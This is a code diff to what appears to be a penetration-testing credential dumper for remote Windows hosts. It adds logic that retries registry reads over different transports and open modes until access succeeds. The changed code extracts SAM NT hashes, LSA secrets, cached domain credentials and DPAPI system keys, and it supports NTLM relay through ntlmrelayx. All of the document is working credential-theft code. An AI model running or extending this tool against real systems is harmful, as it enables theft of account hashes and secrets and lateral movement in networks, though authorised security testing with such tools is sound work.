@@ -210,6 +210,59 @@ def _run(binary, subcmd, auth, extra, verbose=False, timeout=90, **kw):
 def _reg(subcmd, auth, host, extra, verbose=False, timeout=90):
     return _run(REG_BIN, subcmd, auth, [host] + extra, verbose, timeout)[0]
 
+
+class _RegAccess:
+    """How the remote registry on one host accepts our reads, learned by retry. A backup-restore open
+    (-BackupSemantics) is refused on some builds while a plain read works, and the reverse on others;
+    the named pipe can also carry a different token than RPC-over-TCP. ``flags`` is what last worked."""
+    def __init__(self, force_smb=False):
+        self.flags = ['-BackupSemantics'] + (['-PreferSmb'] if force_smb else [])
+        self.announced = False
+        self.last_error = ''
+
+    def read(self, subcmd, auth, host, extra, verbose=False):
+        backup, smb = '-BackupSemantics' in self.flags, '-PreferSmb' in self.flags
+        variants = []
+        for b in (backup, not backup):
+            for s in (smb, not smb):
+                v = (['-BackupSemantics'] if b else []) + (['-PreferSmb'] if s else [])
+                if v not in variants:
+                    variants.append(v)
+        out = ''
+        for i, v in enumerate(variants):
+            out, _rc, err = _run(REG_BIN, subcmd, auth, [host] + v + extra,
+                                 verbose=verbose, with_stderr=True)
+            if out.strip():
+                if i and not self.announced:
+                    print(f'[*] {host}: registry reads use {" ".join(v) or "plain opens"}'
+                          f' ({" ".join(variants[0]) or "plain opens"} was refused)', file=sys.stderr)
+                    self.announced = True
+                self.flags = v
+                return out
+            if i == 0:
+                self.last_error = next((l.strip() for l in (err or '').splitlines()
+                                        if 'Exception' in l or 'ERROR_' in l), '')
+                if 'ACCESS_DENIED' not in self.last_error:
+                    return out        # not a permission problem: the other doors will not help
+        return out
+
+
+_REG_ACCESS = {}
+
+
+def _reg_access(host, force_smb=False):
+    a = _REG_ACCESS.get(host)
+    if a is None:
+        a = _REG_ACCESS[host] = _RegAccess(force_smb)
+    elif force_smb and '-PreferSmb' not in a.flags:
+        a.flags.append('-PreferSmb')
+    return a
+
+
+def _reg_read(subcmd, auth, host, extra, verbose=False, force_smb=False):
+    """Reg subcommand on one host with the open mode that works there (see _RegAccess); returns stdout."""
+    return _reg_access(host, force_smb).read(subcmd, auth, host, extra, verbose)
+
 def _ldap(subcmd, auth, host, extra, verbose=False, timeout=60):
     return _run(LDAP_BIN, subcmd, auth, [host] + extra, verbose, timeout)[0]
 
@@ -358,12 +411,32 @@ def _syskey_from_output(raw):
 
 # ── SAM hashes ────────────────────────────────────────────────────────────────
 
-def _dump_sam(host, auth, syskey_hex, out, verbose=False, smb_flags=None):
-    """Read raw SAM F/V values via Reg, decrypt locally. Works across all OS versions."""
+def _dump_sam_native(host, auth, out, verbose=False):
+    """Reg dumpsam: Titanis reads and decrypts the SAM itself. Needs the backup-restore open on some builds
+    and plain on others - _RegAccess learns which. Returns {user: nt_hash}; empty when dumpsam gave nothing."""
+    raw = _reg_read('dumpsam', auth, host, ['-ConsoleOutputStyle', 'Csv'], verbose=verbose)
+    hashes = {}
+    for row in csv.DictReader(io.StringIO(raw)):
+        user = (row.get('AccountName') or '').strip()
+        rid  = (row.get('Rid') or '').replace(',', '').strip()
+        nt   = (row.get('NtlmHashText') or '').strip().lower()
+        if user and rid:
+            nt = nt or EMPTY_NT
+            out.append(f'{user}:{rid}:{EMPTY_LM}:{nt}:::')
+            hashes[user.lower()] = nt
+    if verbose:
+        print(f'  [dbg] dumpsam: {len(hashes)} accounts', file=sys.stderr)
+    return hashes
+
+
+def _dump_sam(host, auth, syskey_hex, out, verbose=False):
+    """SAM hashes: Titanis dumpsam first; if it yields nothing (a Titanis NullRef on 2012R2), read the raw
+    F/V values via Reg and decrypt locally. Works across all OS versions."""
     out.append(f'\n[*] SAM Hashes ({host})')
     out.append('-' * 60)
-    if smb_flags is None:
-        smb_flags = []
+    hashes = _dump_sam_native(host, auth, out, verbose)
+    if hashes:
+        return hashes
 
     if not syskey_hex or syskey_hex == '(not retrieved)':
         print('  [!] SAM decrypt needs syskey', file=sys.stderr)
@@ -372,10 +445,10 @@ def _dump_sam(host, auth, syskey_hex, out, verbose=False, smb_flags=None):
     bootkey = bytes.fromhex(syskey_hex)
 
     # Step 1: Read SAM domain F value (contains encrypted domain key)
-    f_raw = _reg('list', auth, host,
-                 ['-BackupSemantics', r'HKLM\SAM\SAM\Domains\Account',
-                  '-IncludeData', '-ConsoleOutputStyle', 'Csv'] + smb_flags,
-                 verbose=verbose)
+    f_raw = _reg_read('list', auth, host,
+                      [r'HKLM\SAM\SAM\Domains\Account',
+                       '-IncludeData', '-ConsoleOutputStyle', 'Csv'],
+                      verbose=verbose)
     f_hex = None
     for row in csv.DictReader(io.StringIO(f_raw)):
         name = (row.get('Name') or row.get('ValueName') or '').strip()
@@ -402,11 +475,10 @@ def _dump_sam(host, auth, syskey_hex, out, verbose=False, smb_flags=None):
               file=sys.stderr)
 
     # Step 3: List user RIDs under SAM\Users
-    users_raw = _reg('list', auth, host,
-                     ['-BackupSemantics',
-                      r'HKLM\SAM\SAM\Domains\Account\Users',
-                      '-ConsoleOutputStyle', 'Csv'] + smb_flags,
-                     verbose=verbose)
+    users_raw = _reg_read('list', auth, host,
+                          [r'HKLM\SAM\SAM\Domains\Account\Users',
+                           '-ConsoleOutputStyle', 'Csv'],
+                          verbose=verbose)
     rids = []
     for row in csv.DictReader(io.StringIO(users_raw)):
         key = (row.get('Name') or row.get('KeyName') or '').strip()
@@ -422,11 +494,10 @@ def _dump_sam(host, auth, syskey_hex, out, verbose=False, smb_flags=None):
     # Step 4: Read each user's V value and decrypt NT hash
     hashes = {}
     for rid, rid_hex in rids:
-        v_raw = _reg('list', auth, host,
-                     ['-BackupSemantics',
-                      rf'HKLM\SAM\SAM\Domains\Account\Users\{rid_hex}',
-                      '-IncludeData', '-ConsoleOutputStyle', 'Csv'] + smb_flags,
-                     verbose=verbose)
+        v_raw = _reg_read('list', auth, host,
+                          [rf'HKLM\SAM\SAM\Domains\Account\Users\{rid_hex}',
+                           '-IncludeData', '-ConsoleOutputStyle', 'Csv'],
+                          verbose=verbose)
         v_hex = None
         for row in csv.DictReader(io.StringIO(v_raw)):
             name = (row.get('Name') or row.get('ValueName') or '').strip()
@@ -671,9 +742,9 @@ def _dump_cache(hostname, raw_csv, nlkm_hex, out):
 
 def _resolve_service_account(svc_name, host, auth, verbose=False):
     key = rf'HKLM\SYSTEM\CurrentControlSet\Services\{svc_name}'
-    raw = _reg('list', auth, host,
-               ['-BackupSemantics', key, '-IncludeData', '-ConsoleOutputStyle', 'Csv'],
-               verbose=verbose)
+    raw = _reg_read('list', auth, host,
+                    [key, '-IncludeData', '-ConsoleOutputStyle', 'Csv'],
+                    verbose=verbose)
     if not raw:
         return None
     for row in csv.DictReader(io.StringIO(raw)):
@@ -1741,8 +1812,7 @@ def _dump_backupkey(host: str, args, auth: list, out: list):
 # ── DPAPI: helpers ────────────────────────────────────────────────────────────
 
 def _fetch_dpapi_system(host: str, auth: list, verbose: bool) -> str:
-    raw = _reg('dumplsasecrets', auth, host,
-               ['-BackupSemantics', '-ConsoleOutputStyle', 'Csv'], verbose)
+    raw = _reg_read('dumplsasecrets', auth, host, ['-ConsoleOutputStyle', 'Csv'], verbose)
     for row in csv.DictReader(io.StringIO(raw)):
         if row.get('Name', '').strip() == 'DPAPI_SYSTEM':
             return (row.get('CurrentValueHex', '') or '').strip()
@@ -1751,8 +1821,7 @@ def _fetch_dpapi_system(host: str, auth: list, verbose: bool) -> str:
 
 def _fetch_sam_nt_hashes(host: str, auth: list, verbose: bool) -> dict:
     """Re-fetch SAM hashes for DPAPI masterkey decrypt when not already available."""
-    sk_raw, _rc = _run(REG_BIN, 'syskey', auth,
-                        [host, '-BackupSemantics'], verbose=verbose)
+    sk_raw = _reg_read('syskey', auth, host, [], verbose=verbose)
     syskey = _syskey_from_output(sk_raw)
     if syskey == '(not retrieved)':
         return {}
@@ -2129,37 +2198,21 @@ def dump_host(host, args, auth):
     else:
         need_syskey = args.sam or args.lsa or args.cache
         _reg_auth_failed = False
-        _reg_fail_rc     = 0
         _reg_fail_why    = ''
-        # Relay mode: Titanis Reg normally uses RPC-over-TCP (port 135) which
-        # ntlmrelayx SOCKS cannot relay. -PreferSmb forces named-pipe transport
-        # so all connections stay on port 445. It is also the retry below: the
-        # TCP session can carry a different token than SMB (seen: service start
-        # allowed as this user, registry read denied).
-        _smb_flags = ['-PreferSmb'] if getattr(args, 'no_pass', False) else []
+        # Relay mode: Titanis Reg normally uses RPC-over-TCP (port 135) which ntlmrelayx SOCKS cannot relay,
+        # so every read is forced over the named pipe. Otherwise the open mode is learned per host (_RegAccess).
+        _force_smb = bool(getattr(args, 'no_pass', False))
 
         with _RemoteRegistry(host if need_syskey else None, auth,
                              verbose=args.verbose):
             if need_syskey:
                 if args.verbose:
                     print(f'[*] {host}: syskey', file=sys.stderr)
-                sk_raw, sk_rc, sk_err = _run(REG_BIN, 'syskey', auth,
-                                             [host, '-BackupSemantics'] + _smb_flags,
-                                             verbose=args.verbose, with_stderr=True)
-                if _syskey_from_output(sk_raw) == '(not retrieved)' and '-PreferSmb' not in _smb_flags:
-                    print(f'[*] {host}: syskey refused over RPC/TCP, retrying over the named pipe (-PreferSmb)',
-                          file=sys.stderr)
-                    sk_raw, sk_rc, sk_err = _run(REG_BIN, 'syskey', auth,
-                                                 [host, '-BackupSemantics', '-PreferSmb'],
-                                                 verbose=args.verbose, with_stderr=True)
-                    if _syskey_from_output(sk_raw) != '(not retrieved)':
-                        _smb_flags = ['-PreferSmb']
-                syskey_val = _syskey_from_output(sk_raw)
+                syskey_val = _syskey_from_output(
+                    _reg_read('syskey', auth, host, [], verbose=args.verbose, force_smb=_force_smb))
                 if syskey_val == '(not retrieved)':
                     _reg_auth_failed = True
-                    _reg_fail_rc     = sk_rc
-                    _reg_fail_why    = next((l.strip() for l in (sk_err or '').splitlines()
-                                             if 'Exception' in l or 'ERROR_' in l), '')
+                    _reg_fail_why    = _reg_access(host).last_error
                 else:
                     syskey_line = f'[*] SYSKEY: {syskey_val}'
                     if args.sam:   sec_sam.append(syskey_line)
@@ -2170,36 +2223,33 @@ def dump_host(host, args, auth):
                 if args.sam:
                     if args.verbose:
                         print(f'[*] {host}: SAM hashes', file=sys.stderr)
-                    sam_hashes = _dump_sam(
-                        host, auth, syskey_val, sec_sam,
-                        verbose=args.verbose, smb_flags=_smb_flags)
+                    sam_hashes = _dump_sam(host, auth, syskey_val, sec_sam, verbose=args.verbose)
 
                 nlkm_hex = None
                 if args.lsa:
                     if args.verbose:
                         print(f'[*] {host}: LSA secrets', file=sys.stderr)
-                    lsa_raw = _reg('dumplsasecrets', auth, host,
-                                   ['-BackupSemantics', '-ConsoleOutputStyle', 'Csv'] + _smb_flags,
-                                   verbose=args.verbose)
+                    lsa_raw = _reg_read('dumplsasecrets', auth, host,
+                                        ['-ConsoleOutputStyle', 'Csv'], verbose=args.verbose)
                     nlkm_hex, dpapi_system_hex = _dump_lsa(host, lsa_raw, auth, sec_lsa,
                                                             verbose=args.verbose)
 
                 if args.cache:
                     if args.verbose:
                         print(f'[*] {host}: credential cache', file=sys.stderr)
-                    cache_raw = _reg('list', auth, host,
-                                     ['-BackupSemantics', r'HKLM\SECURITY\Cache',
-                                      '-IncludeData', '-ConsoleOutputStyle', 'Csv'] + _smb_flags,
-                                     verbose=args.verbose)
+                    cache_raw = _reg_read('list', auth, host,
+                                          [r'HKLM\SECURITY\Cache',
+                                           '-IncludeData', '-ConsoleOutputStyle', 'Csv'],
+                                          verbose=args.verbose)
                     _dump_cache(host, cache_raw, nlkm_hex, sec_cache)
 
         if _reg_auth_failed:
-            why = _reg_fail_why or f'Reg returned no output (rc={_reg_fail_rc})'
+            why = _reg_fail_why or 'Reg returned no output'
             if 'ACCESS_DENIED' in why:
                 msg = (f'[!] {host} — registry read refused: {why}\n'
-                       f'    Not a logon failure: the SCM session worked (RemoteRegistry start/stop), but the\n'
-                       f'    registry session did not carry an admin token - check local Administrators membership\n'
-                       f'    on the host (local accounts get a filtered token over the network)')
+                       f'    Tried TCP and named pipe, backup-restore and plain opens: the registry session carried no admin\n'
+                       f'    token on any of them. If the account is in the local Administrators group and another registry\n'
+                       f'    tool works, run with -v and compare the open it uses; otherwise the account is not admin here.')
                 status = 'registry read refused (no admin token on the registry session)'
             else:
                 msg = (f'[!] {host} — syskey not retrieved: {why}\n'
